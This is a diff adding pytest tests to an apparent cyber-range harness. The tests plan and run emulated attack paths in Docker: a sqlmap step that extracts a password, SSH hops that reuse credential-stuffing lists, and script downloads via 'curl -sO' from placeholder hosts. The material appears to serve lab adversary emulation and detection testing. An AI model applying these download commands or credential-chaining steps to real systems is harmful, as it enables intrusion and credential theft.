@@ -10,14 +10,16 @@ import dataclasses
 import hashlib
 import io
 import json
+import shlex
 import tarfile
 import textwrap
 from pathlib import Path
 from types import SimpleNamespace
 
 import pytest
+import yaml
 
-from bluefire_lab.range import build, engine
+from bluefire_lab.range import build, engine, sqlmap_step, transport
 from bluefire_lab.range import path as range_path
 from bluefire_lab.range import spec as range_spec
 
@@ -49,6 +51,24 @@ DOWNLOAD = """\
         description: what to fetch
         type: string
         default: https://example.com/a.sh
+    executor:
+      name: sh
+      command: |
+        curl -sO #{remote_url}
+      cleanup_command: rm -f a.sh
+    """
+
+DOWNLOAD_WITH_PREREQ = """\
+    input_arguments:
+      remote_url:
+        description: what to fetch
+        type: string
+        default: https://example.com/a.sh
+    dependency_executor_name: sh
+    dependencies:
+      - description: a working folder
+        prereq_command: test -d /tmp
+        get_prereq_command: null
     executor:
       name: sh
       command: |
@@ -105,6 +125,47 @@ def load(tmp_path: Path, test: str, *steps: dict, goal: dict | None = None) -> r
     return range_path.load(spec, path, technique(tmp_path, test))
 
 
+def transport_spec() -> range_spec.Spec:
+    spec = range_spec.load(RANGE_ONE)
+    attacker = spec.hosts["attacker"]
+    spec.hosts["attacker"] = dataclasses.replace(
+        attacker,
+        known_hosts=(*attacker.known_hosts, range_spec.KnownHosts("root", ("web",))),
+    )
+    return spec
+
+
+def ssh_transport(
+    kind: str = "password-list",
+    path: str = "/tmp/credstuffuserpass.txt",
+    from_step: str = "s01",
+) -> dict:
+    return {
+        "kind": "ssh",
+        "source": "attacker",
+        "target": "web",
+        "account": "webadmin",
+        "credential": {"kind": kind, "path": path, "from_step": from_step},
+    }
+
+
+def entry_step() -> dict:
+    return a_step(
+        id="s01",
+        host="attacker",
+        to="web",
+        account="root",
+        args={"remote_url": "http://web/a.sh"},
+    )
+
+
+def transported_step(tmp_path: Path, test: str = DOWNLOAD_WITH_PREREQ) -> range_path.Step:
+    document = {
+        "steps": [entry_step(), a_step(id="s02", transport=ssh_transport())],
+    }
+    return range_path.load(transport_spec(), document, technique(tmp_path, test)).steps[1]
+
+
 def test_a_step_that_reaches_a_host_it_shares_a_network_with_loads(tmp_path: Path) -> None:
     plan = load(tmp_path, DOWNLOAD, a_step())
 
@@ -112,6 +173,59 @@ def test_a_step_that_reaches_a_host_it_shares_a_network_with_loads(tmp_path: Pat
     assert step.attack == ("sh", "-c", "curl -sO http://inet/a.sh")
     assert step.undo == ("sh", "-c", "rm -f a.sh")
     assert plan.upload_host == "inet"
+
+
+@pytest.mark.parametrize(
+    ("kind", "credential_path"),
+    [
+        ("password-list", "/tmp/credstuffuserpass.txt"),
+        ("password", "/run/bluefire/release-manager.password"),
+    ],
+)
+def test_a_step_can_opt_in_to_a_validated_ssh_route_from_its_own_earlier_step(
+    tmp_path: Path, kind: str, credential_path: str
+) -> None:
+    document = {
+        "steps": [
+            entry_step(),
+            a_step(
+                id="s02",
+                transport=ssh_transport(kind, credential_path),
+            ),
+        ]
+    }
+
+    step = range_path.load(transport_spec(), document, technique(tmp_path, DOWNLOAD)).steps[1]
+
+    assert step.transport == transport.SshTransport(
+        source="attacker",
+        target="web",
+        account="webadmin",
+        credential=transport.Credential(kind, credential_path, "s01"),
+    )
+
+
+def test_transport_provenance_cannot_cross_named_routes(tmp_path: Path) -> None:
+    document = named_path(
+        ("password-door", [entry_step()]),
+        ("web-door", [a_step(id="s02", transport=ssh_transport())]),
+        default="web-door",
+    )
+
+    with pytest.raises(range_spec.SpecError, match="from_step 's01' must name an earlier path step"):
+        range_path.load(transport_spec(), document, technique(tmp_path, DOWNLOAD))
+
+
+def test_atomic_path_transport_accepts_only_the_two_password_credential_forms(tmp_path: Path) -> None:
+    document = {
+        "steps": [
+            entry_step(),
+            a_step(id="s02", transport=ssh_transport("key", "/tmp/recovered-key")),
+        ]
+    }
+
+    with pytest.raises(range_spec.SpecError, match="credential.kind must be password or password-list"):
+        range_path.load(transport_spec(), document, technique(tmp_path, DOWNLOAD))
 
 
 @pytest.mark.parametrize(
@@ -208,6 +322,194 @@ def test_a_test_without_a_published_cleanup_runs_none_although_upstream_gives_an
 def test_two_steps_with_the_same_id_are_refused(tmp_path: Path) -> None:
     with pytest.raises(range_spec.SpecError, match="another step has the same id"):
         load(tmp_path, DOWNLOAD, a_step(), a_step())
+
+
+def named_path(*routes: tuple[str, list[dict]], default: str = "password-door") -> dict:
+    return {
+        "default_route": default,
+        "routes": [{"name": name, "steps": steps} for name, steps in routes],
+    }
+
+
+def shop_document(*later_steps: dict) -> tuple[range_spec.Spec, dict]:
+    """A small named route with range one's exact tool step and optional Atomic steps."""
+
+    document = range_spec.read(RANGE_ONE.read_text(encoding="utf-8"))
+    shop = next(route for route in document["path"]["routes"] if route["name"] == "shop")
+    path = {
+        "default_route": "shop",
+        "routes": [{"name": "shop", "steps": [copy.deepcopy(shop["steps"][0]), *later_steps]}],
+    }
+    document["path"] = path
+    text = yaml.safe_dump(document, sort_keys=False)
+    return range_spec.parse(document, text, RANGE_ONE.parent), path
+
+
+def release_transport(path: str = sqlmap_step.PASSWORD_FILE) -> dict:
+    return {
+        "kind": "ssh",
+        "source": "attacker",
+        "target": "web",
+        "account": "release-manager",
+        "credential": {"kind": "password", "path": path, "from_step": "t01"},
+    }
+
+
+def test_typed_sqlmap_step_plans_without_an_atomic_file_and_keeps_exact_vectors(tmp_path: Path) -> None:
+    spec, document = shop_document()
+
+    plan = range_path.load(spec, document, tmp_path / "atomics")
+
+    assert plan.route == "shop"
+    assert [step.id for step in plan.steps] == ["t01"]
+    step = plan.steps[0]
+    invocation = sqlmap_step.parse("sqlmap", step.args)
+    assert step.tool == "sqlmap" and step.technique is None and step.guid is None
+    assert (step.setup_argv, step.attack, step.published_argv, step.post_argv) == (
+        invocation.setup_argv,
+        invocation.launch_argv,
+        invocation.published_argv,
+        invocation.post_argv,
+    )
+
+
+def test_sqlmap_output_is_the_exact_password_credential_of_the_next_ssh_step(tmp_path: Path) -> None:
+    next_step = a_step(
+        id="t02",
+        account="release-manager",
+        transport=release_transport(),
+    )
+    spec, document = shop_document(next_step)
+
+    plan = range_path.load(spec, document, technique(tmp_path, DOWNLOAD))
+
+    assert [step.id for step in plan.steps] == ["t01", "t02"]
+    assert plan.steps[1].transport.credential == transport.Credential(
+        "password", sqlmap_step.PASSWORD_FILE, "t01"
+    )
+
+    next_step["transport"] = release_transport("/run/bluefire/other.password")
+    wrong_spec, wrong_document = shop_document(next_step)
+    with pytest.raises(
+        range_spec.SpecError, match="must be password at /run/bluefire/release-manager.password"
+    ):
+        range_path.load(wrong_spec, wrong_document, technique(tmp_path / "wrong", DOWNLOAD))
+
+    independent_spec, independent_document = shop_document(a_step(id="t02"))
+    with pytest.raises(range_spec.SpecError, match="every step after published tool t01"):
+        range_path.load(
+            independent_spec,
+            independent_document,
+            technique(tmp_path / "independent", DOWNLOAD),
+        )
+
+
+def test_named_path_uses_its_default_or_an_explicit_route(tmp_path: Path) -> None:
+    spec = range_spec.load(RANGE_ONE)
+    document = named_path(
+        ("password-door", [a_step(id="s01")]),
+        ("web-door", [a_step(id="s02", args={"remote_url": "http://inet/b.sh"})]),
+    )
+    atomics = technique(tmp_path, DOWNLOAD)
+
+    default = range_path.load(spec, document, atomics)
+    selected = range_path.load(spec, document, atomics, "web-door")
+
+    assert (default.route, [step.id for step in default.steps]) == ("password-door", ["s01"])
+    assert (selected.route, [step.id for step in selected.steps]) == ("web-door", ["s02"])
+
+
+def test_section_returns_only_the_default_or_selected_named_route() -> None:
+    document = range_spec.read(RANGE_ONE.read_text(encoding="utf-8"))
+    document["path"] = named_path(
+        ("password-door", [a_step(id="s01")]),
+        ("web-door", [a_step(id="s02")]),
+    )
+    spec = range_spec.parse(document, yaml.safe_dump(document), RANGE_ONE.parent)
+
+    assert [step["id"] for step in range_path.section(spec)["steps"]] == ["s01"]
+    assert [step["id"] for step in range_path.section(spec, "web-door")["steps"]] == ["s02"]
+    with pytest.raises(range_spec.SpecError, match="unknown route 'missing'"):
+        range_path.section(spec, "missing")
+
+
+def test_named_path_refuses_an_unknown_route_and_a_route_on_a_legacy_path(tmp_path: Path) -> None:
+    spec = range_spec.load(RANGE_ONE)
+    atomics = technique(tmp_path, DOWNLOAD)
+    document = named_path(("password-door", [a_step()]))
+
+    with pytest.raises(range_spec.SpecError, match="unknown route 'missing'"):
+        range_path.load(spec, document, atomics, "missing")
+    with pytest.raises(range_spec.SpecError, match="one unnamed path"):
+        range_path.load(spec, {"steps": [a_step()]}, atomics, "password-door")
+
+
+def test_named_path_validates_an_unselected_route_before_returning_the_selected_one(
+    tmp_path: Path,
+) -> None:
+    spec = range_spec.load(RANGE_ONE)
+    document = named_path(
+        ("password-door", [a_step(id="s01")]),
+        ("web-door", [a_step(id="s02", account="not-an-account")]),
+    )
+
+    with pytest.raises(range_spec.SpecError, match="step s02 runs as 'not-an-account'"):
+        range_path.load(spec, document, technique(tmp_path, DOWNLOAD), "password-door")
+
+    invalid_goal = named_path(
+        ("password-door", [a_step(id="s01")]),
+        ("web-door", [a_step(id="s02")]),
+    )
+    invalid_goal["routes"][1]["goal"] = {"plain": "not reached", "after": "missing", "check": {}}
+    with pytest.raises(range_spec.SpecError, match="after names 'missing'"):
+        range_path.load(spec, invalid_goal, technique(tmp_path, DOWNLOAD), "password-door")
+
+
+def test_engine_records_and_executes_only_the_selected_named_route(monkeypatch, tmp_path: Path) -> None:
+    plan = load(tmp_path, DOWNLOAD, a_step(id="web01"))
+    selected = dataclasses.replace(plan, route="web-door")
+    run = engine.Run(range_spec.load(RANGE_ONE), RANGE_ONE.name, tmp_path / "run", None, 0)
+    run.plan = selected
+    run.manifest["plants"] = {"passed": True}
+    executed = {}
+
+    class Executor:
+        blind = None
+
+        def __init__(self, actual_run, actual_plan, addresses):
+            executed.update(run=actual_run, plan=actual_plan, addresses=addresses)
+
+        def run_path(self) -> None:
+            return None
+
+    monkeypatch.setattr(range_path, "Executor", Executor)
+
+    run.run_path()
+
+    assert executed == {"run": run, "plan": selected, "addresses": {}}
+    assert run.manifest["path"]["route"] == "web-door"
+    assert run.manifest["path"]["planned"] == ["web01"]
+    assert run.manifest["path"]["steps"] == []
+
+
+def test_engine_refuses_a_route_on_a_legacy_spec_before_output_or_docker(
+    monkeypatch, tmp_path: Path, capsys
+) -> None:
+    out = tmp_path / "run"
+    document = range_spec.read(RANGE_ONE.read_text(encoding="utf-8"))
+    document["path"] = {"steps": [a_step()]}
+    legacy = tmp_path / "legacy-range.yaml"
+    legacy.write_text(yaml.safe_dump(document, sort_keys=False), encoding="utf-8")
+
+    def no_docker(*arguments, **options):
+        raise AssertionError("route selection must be refused before Docker")
+
+    monkeypatch.setattr(engine, "docker", no_docker)
+
+    assert range_spec.load(legacy).routes == ()
+    assert engine.run(legacy, out, route="web-door") == engine.EXIT_REFUSED
+    assert not out.exists()
+    assert "the spec has one unnamed path" in capsys.readouterr().out
 
 
 def test_the_goal_must_come_after_a_step_of_the_path(tmp_path: Path) -> None:
@@ -368,23 +670,445 @@ def test_what_happened_follows_the_prereq_the_exit_the_check_and_a_stop(
 
 CONTAINER = "c" * 64
 COMMAND = "sh -c curl -sO http://inet/a.sh"
+ATTACKER_CONTAINER = "a" * 64
 
 
-def exec_event(action: str, exec_id: str, nano: int, **attributes: str) -> str:
+def exec_event(
+    action: str,
+    exec_id: str,
+    nano: int,
+    container: str = CONTAINER,
+    container_name: str = "bluefire-lab-r1-web",
+    **attributes: str,
+) -> str:
     """One line of `docker events --format '{{json .}}'` for an exec on a container, as Docker 29 writes it."""
 
     event = {
         "Type": "container",
         "Action": action,
         "Actor": {
-            "ID": CONTAINER,
-            "Attributes": {"execID": exec_id, "name": "bluefire-lab-r1-web", **attributes},
+            "ID": container,
+            "Attributes": {"execID": exec_id, "name": container_name, **attributes},
         },
         "scope": "local",
         "time": nano // 1_000_000_000,
         "timeNano": nano,
     }
     return json.dumps(event) + "\n"
+
+
+def test_sqlmap_runs_setup_quiet_stock_tool_post_extraction_then_effect_check(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    spec, document = shop_document()
+    step = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.add(ATTACKER_CONTAINER)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER}
+    launched: list[tuple[str, ...]] = []
+    order: list[str] = []
+
+    class Exec:
+        returncode = 0
+
+        def __init__(self, command: list[str], *_, **__) -> None:
+            inner = tuple(command[command.index(ATTACKER_CONTAINER) + 1 :])
+            launched.append(inner)
+            order.append("launch")
+            number = len(launched)
+            start = 1_795_472_122_000_000_000 + number * 1_000_000_000
+            watch.feed(
+                [
+                    exec_event(
+                        f"exec_create: {' '.join(inner)}",
+                        f"tool-{number}",
+                        start - 100,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        f"exec_start: {' '.join(inner)}",
+                        f"tool-{number}",
+                        start,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        "exec_die",
+                        f"tool-{number}",
+                        start + 500_000_000,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                        exitCode="0",
+                    ),
+                ]
+            )
+
+        def poll(self) -> int:
+            return 0
+
+    def check(identifier, script, timeout, tag, account="root"):
+        order.append("check")
+        assert (identifier, script, account) == (
+            ATTACKER_CONTAINER,
+            sqlmap_step.EFFECT_CHECK_RUN,
+            "root",
+        )
+        return SimpleNamespace(returncode=0, stdout="", stderr="")
+
+    run.execute = check
+    monkeypatch.setattr(range_path.subprocess, "Popen", Exec)
+    monkeypatch.setattr(range_path, "GRACE_SECONDS", 0)
+
+    record = range_path.Executor(run, range_path.Plan((step,), None, None, "shop"), {}).step(step)
+
+    assert launched == [step.setup_argv, step.attack, step.post_argv]
+    assert order == ["launch", "launch", "launch", "check"]
+    assert record["tool"] == "sqlmap"
+    assert record["argv"] == list(step.published_argv)
+    assert record["launch_argv"] == list(step.attack)
+    assert record["launcher"] == {"host": "attacker", "account": "root"}
+    assert not {"technique", "guid"} & set(record)
+    assert record["setup_run"]["exit_code"] == record["post_run"]["exit_code"] == 0
+    assert record["time_source"] == "daemon" and record["happened"] == range_path.TOOK_EFFECT
+    assert "selected-from-real-csv" not in json.dumps(run.manifest)
+
+
+@pytest.mark.parametrize(
+    ("exit_codes", "expected_launches", "expected_happened", "expected_check"),
+    [
+        ((1,), 1, range_path.NOT_ATTEMPTED, None),
+        ((0, 1), 2, range_path.INCONCLUSIVE, None),
+        ((0, 0, 1), 3, range_path.NO_EFFECT, "fail"),
+    ],
+)
+def test_sqlmap_phase_failure_never_runs_a_later_phase_or_the_effect_check(
+    tmp_path: Path,
+    monkeypatch: pytest.MonkeyPatch,
+    exit_codes: tuple[int, ...],
+    expected_launches: int,
+    expected_happened: str,
+    expected_check: str | None,
+) -> None:
+    spec, document = shop_document()
+    step = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.add(ATTACKER_CONTAINER)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER}
+    remaining = iter(exit_codes)
+    launched: list[tuple[str, ...]] = []
+
+    class Exec:
+        def __init__(self, command: list[str], *_, **__) -> None:
+            self.returncode = next(remaining)
+            inner = tuple(command[command.index(ATTACKER_CONTAINER) + 1 :])
+            launched.append(inner)
+            number = len(launched)
+            start = 1_795_472_122_000_000_000 + number * 1_000_000_000
+            watch.feed(
+                [
+                    exec_event(
+                        f"exec_create: {' '.join(inner)}",
+                        f"tool-failure-{number}",
+                        start - 100,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        f"exec_start: {' '.join(inner)}",
+                        f"tool-failure-{number}",
+                        start,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        "exec_die",
+                        f"tool-failure-{number}",
+                        start + 500_000_000,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                        exitCode=str(self.returncode),
+                    ),
+                ]
+            )
+
+        def poll(self) -> int:
+            return self.returncode
+
+    def no_check(*_args, **_kwargs):
+        raise AssertionError("the effect check must not run after a failed tool phase")
+
+    run.execute = no_check
+    monkeypatch.setattr(range_path.subprocess, "Popen", Exec)
+
+    record = range_path.Executor(run, range_path.Plan((step,), None, None, "shop"), {}).step(step)
+
+    assert len(launched) == expected_launches
+    assert launched == [step.setup_argv, step.attack, step.post_argv][:expected_launches]
+    assert record["happened"] == expected_happened
+    assert (record.get("check") or {}).get("result") == expected_check
+    assert ("post_run" in record) == (expected_launches == 3)
+    assert "selected-from-real-csv" not in json.dumps(run.manifest)
+
+
+def test_a_timed_out_extractor_is_inconclusive_and_never_runs_the_effect_check(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    spec, document = shop_document()
+    step = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.add(ATTACKER_CONTAINER)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER}
+    executor = range_path.Executor(run, range_path.Plan((step,), None, None, "shop"), {})
+    phases: list[str] = []
+
+    def execute_phase(_step, _tag, _argv, _timeout, folder, name):
+        phases.append(name)
+        (folder / f"{name}.stdout").write_text("", encoding="utf-8")
+        (folder / f"{name}.stderr").write_text("", encoding="utf-8")
+        timed_out = name == "post"
+        return {
+            "exit_code": -9 if timed_out else 0,
+            "timed_out": timed_out,
+            "stopped": False,
+            "stderr": "",
+            "started_ns": 1_795_472_122_000_000_000,
+            "ended_ns": 1_795_472_122_500_000_000,
+            "seconds": 0.5,
+            "time_source": "daemon",
+        }
+
+    def no_check(*_args, **_kwargs):
+        raise AssertionError("the effect check must not run after the extractor timed out")
+
+    monkeypatch.setattr(executor, "exec", execute_phase)
+    run.execute = no_check
+
+    record = executor.step(step)
+
+    assert phases == ["setup", "attack", "post"]
+    assert record["post_run"]["timed_out"] is True
+    assert record["check"] == {
+        "result": "error",
+        "parts": [{"kind": "tool_post", "result": "error"}],
+    }
+    assert record["happened"] == range_path.INCONCLUSIVE
+
+
+def test_a_tool_step_without_effect_prevents_the_remaining_credential_dependent_path(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    spec, document = shop_document()
+    tool = range_path.load(spec, document, tmp_path / "atomics").steps[0]
+    later = SimpleNamespace(
+        id="t02",
+        tool=None,
+        cleanup="none",
+        transport=SimpleNamespace(credential=SimpleNamespace(from_step="t01")),
+    )
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    goal = range_path.Goal("the dependent path finishes", "t02", "", "", "", ("", ""))
+    executor = range_path.Executor(run, range_path.Plan((tool, later), goal, None, "shop"), {})
+    called: list[str] = []
+
+    def step(current):
+        called.append(current.id)
+        record = {"id": current.id, "happened": range_path.NO_EFFECT}
+        executor.record["steps"].append(record)
+        return record
+
+    monkeypatch.setattr(executor, "step", step)
+
+    executor.run_path()
+
+    assert called == ["t01"]
+    assert executor.record["steps"] == [{"id": "t01", "happened": range_path.NO_EFFECT}]
+    assert executor.record["notes"][-1] == (
+        "Step t02 and the remaining path were not attempted because published tool step t01 did not produce "
+        "its declared credential."
+    )
+    assert executor.record["goal"] == {
+        "plain": "the dependent path finishes",
+        "after": "t02",
+        "passed": None,
+        "why": "not checked because published tool step t01 did not produce its credential",
+    }
+
+
+def test_a_transported_steps_published_commands_exec_only_on_its_attacker_launcher(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    step = transported_step(tmp_path)
+    assert step.transport is not None
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.update({ATTACKER_CONTAINER, CONTAINER})
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER, "web": CONTAINER}
+    launched: list[list[str]] = []
+
+    class Exec:
+        returncode = 0
+
+        def __init__(self, command: list[str], *_, **__) -> None:
+            launched.append(command)
+            inner = tuple(command[command.index(ATTACKER_CONTAINER) + 1 :])
+            number = len(launched)
+            start = 1_795_472_122_000_000_000 + number * 1_000_000_000
+            watch.feed(
+                [
+                    exec_event(
+                        f"exec_create: {' '.join(inner)}",
+                        f"e{number}",
+                        start - 100,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        f"exec_start: {' '.join(inner)}",
+                        f"e{number}",
+                        start,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        "exec_die",
+                        f"e{number}",
+                        start + 500_000_000,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                        exitCode="0",
+                    ),
+                ]
+            )
+
+        def poll(self) -> int:
+            return 0
+
+    monkeypatch.setattr(range_path.subprocess, "Popen", Exec)
+    monkeypatch.setattr(range_path, "GRACE_SECONDS", 0)
+
+    record = range_path.Executor(run, range_path.Plan((step,), None, None), {}).step(step)
+
+    expected = [
+        list(transport.invocation(ATTACKER_CONTAINER, step.transport, tag, step.workdir, argv).docker_argv)
+        for tag, argv in (
+            ("engine:prereq:s02", step.prereqs[0]),
+            ("step:s02", step.attack),
+            ("cleanup:s02", step.undo),
+        )
+    ]
+    assert launched == expected
+    assert all(ATTACKER_CONTAINER in command and CONTAINER not in command for command in launched)
+    assert (tmp_path / "raw" / "steps" / "s02" / "command").read_text() == (shlex.join(expected[1]) + "\n")
+    assert (record["host"], record["account"]) == ("web", "webadmin")
+    assert record["launcher"] == {"host": "attacker", "account": "root"}
+    assert record["transport"] == {
+        "kind": "ssh",
+        "hops": [{"source": "attacker", "target": "web", "account": "webadmin"}],
+        "credential": {
+            "kind": "password-list",
+            "path": "/tmp/credstuffuserpass.txt",
+            "from_step": "s01",
+        },
+    }
+    assert record["time_source"] == "daemon"
+    assert record["cleanup_run"]["time_source"] == "daemon"
+
+
+def test_a_transported_timeout_kills_the_tag_on_source_then_remote(
+    tmp_path: Path, monkeypatch: pytest.MonkeyPatch
+) -> None:
+    step = transported_step(tmp_path, DOWNLOAD)
+    assert step.transport is not None
+    watch = engine.Watch("bluefire-lab-r1", tmp_path / "events.ndjson", inspect=lambda _: None)
+    watch.containers.update({ATTACKER_CONTAINER, CONTAINER})
+    watch.alive = True
+    run = a_sealed_run(tmp_path, watch)
+    run.containers = {"attacker": ATTACKER_CONTAINER, "web": CONTAINER}
+    executed = []
+    launched: list[list[str]] = []
+
+    def execute(identifier, script, timeout, tag, account):
+        executed.append((identifier, script, timeout, tag, account))
+        return SimpleNamespace(stdout="killed 1\n", stderr="", returncode=0)
+
+    run.execute = execute
+
+    class Hanging:
+        returncode = None
+
+        def __init__(self, command: list[str], *_, **__) -> None:
+            launched.append(command)
+            self.inner = tuple(command[command.index(ATTACKER_CONTAINER) + 1 :])
+            watch.feed(
+                [
+                    exec_event(
+                        f"exec_create: {' '.join(self.inner)}",
+                        "timeout",
+                        1_795_472_122_151_157_000,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                    exec_event(
+                        f"exec_start: {' '.join(self.inner)}",
+                        "timeout",
+                        1_795_472_122_151_157_163,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                    ),
+                ]
+            )
+
+        def poll(self):
+            return self.returncode
+
+        def wait(self, timeout=None):
+            self.returncode = 137
+            watch.feed(
+                [
+                    exec_event(
+                        "exec_die",
+                        "timeout",
+                        1_795_472_123_651_157_163,
+                        ATTACKER_CONTAINER,
+                        "bluefire-lab-r1-attacker",
+                        exitCode="137",
+                    )
+                ]
+            )
+            return self.returncode
+
+        def kill(self) -> None:
+            self.returncode = 137
+
+    monkeypatch.setattr(range_path.subprocess, "Popen", Hanging)
+    executor = range_path.Executor(run, range_path.Plan((step,), None, None), {})
+
+    found = executor.exec(step, "step:s02", step.attack, 0, tmp_path, "attack")
+
+    assert found["timed_out"] and found["time_source"] == "daemon"
+    assert launched and ATTACKER_CONTAINER in launched[0] and CONTAINER not in launched[0]
+    assert [(call[0], call[4]) for call in executed] == [
+        (ATTACKER_CONTAINER, "root"),
+        (CONTAINER, "webadmin"),
+    ]
+    assert all(call[2] == range_path.KILL_SECONDS for call in executed)
+    assert all(call[3] == "engine:kill" for call in executed)
+    assert all("BLUEFIRE_TAG=step:s02" in call[1] for call in executed)
+    assert [(entry["host"], entry["account"]) for entry in run.manifest["path"]["kills"]] == [
+        ("attacker", "root"),
+        ("web", "webadmin"),
+    ]
+    assert run.manifest["path"]["steps"] == []
 
 
 def test_the_steps_times_are_the_daemons_exec_start_and_exec_die_of_its_command(tmp_path: Path) -> None:
